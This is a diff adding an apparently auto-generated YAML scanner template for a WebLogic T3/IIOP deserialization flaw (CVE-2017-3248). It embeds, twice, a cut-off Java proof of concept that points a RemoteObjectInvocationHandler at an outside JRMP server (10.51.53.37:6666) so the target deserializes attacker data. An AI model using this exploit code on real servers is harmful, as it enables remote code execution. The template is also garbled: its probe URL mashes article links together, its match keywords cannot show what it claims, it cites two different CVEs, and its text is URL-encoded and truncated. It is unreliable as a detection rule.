@@ -1,0 +1,79 @@
+Id:
+VulnIde: 'vuln-Tss-19387'
+Name: 'Weblogic T3 (IIOP)协议漏洞分析（三）'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/archive/1800/#toc_cve-2018-3245https://www.anquanke.com/post/id/225137#h3-1https://xz.aliyun.com/t/2479https://paper.seebug.org/1069/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      java.io
+      rmi://
+      ldap://
+      ClassicTransformer
+      Bindings
+      RMI
+      JNDI
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-502'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Weblogic T3 (IIOP)协议漏洞分析（三）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EWeblogic T3 (IIOP)协议漏洞分析（三）%3C/h1%3E
+  %3Cp%3E深蓝 bluE0x00 2023-04-23 22:18%3C/p%3E
+  %3Cp%3E前言%3Cbr%3E
+  最近在看一些其他东西，加上工作内容有些变动，原本的Weblogic分析拖了很久才发出来。时间隔得有点久了，若是文章中有借鉴了其他师傅的内容忘了标注，请指出。之前做复现时顺手挖了3个洞，oracle只收了一个，并且不回复原因...不知道啥情况，待补丁发布之后再另出文章分析吧。正文CVE-2017-3248影响范围WebLogic 10.3.6.0WebLogic 12.1.3.0WebLogic 12.2.1.0WebLogic 12.2.1.1漏洞分析该漏洞本质上是利用RMI的缺陷，通过建立恶意jrmp请求，反序列化来自jrmp server的数据造成反序列化攻击。参考网上资料的流程图：POC：import sun.rmi.server.UnicastRef;import sun.rmi.transport.LiveRef;import sun.rmi.transport.tcp.TCPEndpoint;import java.io.ByteArrayOutputStream;import java.io.IOException;import java.io.ObjectOutputStream;import java.lang.reflect.Proxy;import java.rmi.registry.Registry;import java.rmi.server.ObjID;import java.rmi.server.RemoteObjectInvocationHandler;import java.util.Base64;import java.util.Random;public class CVE_2017_3248 { public static Object getObject() { ObjID id = new ObjID(new Random().nextInt()); TCPEndpoint tcpEndpoint = new TCPEndpoint("10.51.53.37", 6666); UnicastRef unicastRef = new UnicastRef(new LiveRef(id, tcpEndpoint, false)); //经过测试，单独通过UnicastRef也可以触发反序列化，下面两个封装类可有可无 RemoteObjectInvocationHandler handler = new RemoteObjectInvocationHandler(unicastRef); Registry re
+  
+  【判定依据】反序列化利用特征（rmi/ldap 调用迹象）即判定。
+  【语料来源】xsssql（xsssql/aid-50210）
+Solution: |-
+  禁止反序列化不可信数据，升级组件版本，采用白名单类过滤与运行时防护。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=150210
+  https://github.com/gelusus/wxvl
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Weblogic T3 (IIOP)协议漏洞分析（三）
+    Description: |
+      【语料描述】Weblogic T3 (IIOP)协议漏洞分析（三）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EWeblogic T3 (IIOP)协议漏洞分析（三）%3C/h1%3E
+      %3Cp%3E深蓝 bluE0x00 2023-04-23 22:18%3C/p%3E
+      %3Cp%3E前言%3Cbr%3E
+      最近在看一些其他东西，加上工作内容有些变动，原本的Weblogic分析拖了很久才发出来。时间隔得有点久了，若是文章中有借鉴了其他师傅的内容忘了标注，请指出。之前做复现时顺手挖了3个洞，oracle只收了一个，并且不回复原因...不知道啥情况，待补丁发布之后再另出文章分析吧。正文CVE-2017-3248影响范围WebLogic 10.3.6.0WebLogic 12.1.3.0WebLogic 12.2.1.0WebLogic 12.2.1.1漏洞分析该漏洞本质上是利用RMI的缺陷，通过建立恶意jrmp请求，反序列化来自jrmp server的数据造成反序列化攻击。参考网上资料的流程图：POC：import sun.rmi.server.UnicastRef;import sun.rmi.transport.LiveRef;import sun.rmi.transport.tcp.TCPEndpoint;import java.io.ByteArrayOutputStream;import java.io.IOException;import java.io.ObjectOutputStream;import java.lang.reflect.Proxy;import java.rmi.registry.Registry;import java.rmi.server.ObjID;import java.rmi.server.RemoteObjectInvocationHandler;import java.util.Base64;import java.util.Random;public class CVE_2017_3248 { public static Object getObject() { ObjID id = new ObjID(new Random().nextInt()); TCPEndpoint tcpEndpoint = new TCPEndpoint("10.51.53.37", 6666); UnicastRef unicastRef = new UnicastRef(new LiveRef(id, tcpEndpoint, false)); //经过测试，单独通过UnicastRef也可以触发反序列化，下面两个封装类可有可无 RemoteObjectInvocationHandler handler = new RemoteObjectInvocationHandler(unicastRef); Registry re
+      
+      【判定依据】反序列化利用特征（rmi/ldap 调用迹象）即判定。
+      【语料来源】xsssql（xsssql/aid-50210）
+    Solution: |
+      禁止反序列化不可信数据，升级组件版本，采用白名单类过滤与运行时防护。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Insecure Deserialization (xsssql aid-50210)
+    Description: |
+      [Corpus] Insecure Deserialization in the component described by the article (aid-50210). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never deserialize untrusted data; upgrade affected libraries; apply class allowlisting and runtime protection.
+    AffectedProducts: ""
